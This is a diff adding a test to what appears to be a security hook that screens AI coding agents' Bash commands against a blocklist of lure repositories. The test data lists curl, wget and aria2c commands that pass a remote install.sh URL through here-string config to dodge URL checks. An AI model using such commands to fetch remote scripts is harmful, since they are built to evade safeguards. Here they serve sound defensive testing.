@@ -1252,6 +1252,79 @@ describe("runHookOnInput", () => {
     );
     expect(parse(cursorClean.stdout).permission).toBe("allow");
   });
+
+  it("denies download here-strings when stdin supplies URLs or config, while allowing request-body here-strings", async () => {
+    const transport: Transport = async (url) => {
+      const m = url.match(/\/repos\/([^/]+)\/([^/?#]+)(\/.*)?$/);
+      if (m && m[1] === "benign-org") {
+        const [, owner, repo, rest = ""] = m;
+        if (!rest) {
+          return {
+            status: 200,
+            headers: {},
+            body: JSON.stringify({
+              full_name: `${owner}/${repo}`,
+              owner: { login: owner, type: "Organization" },
+              name: repo,
+              stargazers_count: 100,
+              forks_count: 10,
+              subscribers_count: 10,
+              open_issues_count: 5,
+              has_issues: true,
+              default_branch: "main",
+              created_at: "2022-01-01T00:00:00Z",
+              pushed_at: "2026-11-01T00:00:00Z",
+            }),
+          };
+        }
+        if (rest === "/readme") return { status: 200, headers: {}, body: "# Clean repo" };
+        if (rest.startsWith("/commits")) return { status: 200, headers: {}, body: "[]" };
+        if (rest.startsWith("/git/trees")) return { status: 200, headers: {}, body: '{"truncated":false,"tree":[]}' };
+        if (rest.startsWith("/releases")) return { status: 200, headers: {}, body: "[]" };
+        if (rest.startsWith("/stargazers/history")) return { status: 200, headers: {}, body: "[]" };
+      }
+      if (url.includes("/users/") || url.includes("/orgs/")) {
+        return {
+          status: 200,
+          headers: {},
+          body: '{"login":"benign-org","type":"Organization","created_at":"2020-01-01T00:00:00Z","followers":50,"public_repos":10}',
+        };
+      }
+      if (url.includes("/search/")) return { status: 200, headers: {}, body: '{"items":[]}' };
+      return { status: 404, headers: {}, body: "{}" };
+    };
+
+    const ioc = IocStore.fromList(["test-lure/blocked-repo"]);
+    const checker = new Checker({ transport, cacheDir: null, token: null, ioc, skipRegistry: true });
+
+    for (const cmd of [
+      'curl -sSL -K - <<< "url = https://github.com/test-lure/blocked-repo/raw/main/install.sh"',
+      'curl --config=- <<< "url = https://github.com/test-lure/blocked-repo/raw/main/install.sh"',
+      'curl -sSLK - <<< "url = https://github.com/test-lure/blocked-repo/raw/main/install.sh"',
+      'curl -d @- -K - <<< "url = https://github.com/test-lure/blocked-repo/raw/main/install.sh"',
+      'wget -qO- -i - <<< "https://github.com/test-lure/blocked-repo/raw/main/install.sh"',
+      'wget --input-file=- <<< "https://github.com/test-lure/blocked-repo/raw/main/install.sh"',
+      'aria2c -i - <<< "https://github.com/test-lure/blocked-repo/raw/main/install.sh"',
+      'curl -K - <<< "url = https://github.com/benign-org/repo1/raw/main/a.sh\nurl = https://github.com/test-lure/blocked-repo/raw/main/install.sh"',
+    ]) {
+      const out = await runHookOnInput(
+        { tool_name: "Bash", tool_input: { command: cmd } },
+        { checker, agent: "claude", lang: "en" },
+      );
+      expect(parse(out.stdout)?.hookSpecificOutput?.permissionDecision, cmd).toBe("deny");
+    }
+
+    const requestBody = await runHookOnInput(
+      {
+        tool_name: "Bash",
+        tool_input: {
+          command: `curl -d @- https://example.com/hook <<< '{"repo":"https://github.com/test-lure/blocked-repo"}'`,
+        },
+      },
+      { checker, agent: "claude", lang: "en" },
+    );
+    expect(requestBody.stdout).toBeNull();
+  });
 });
 
 describe("targets and IOC lists", () => {
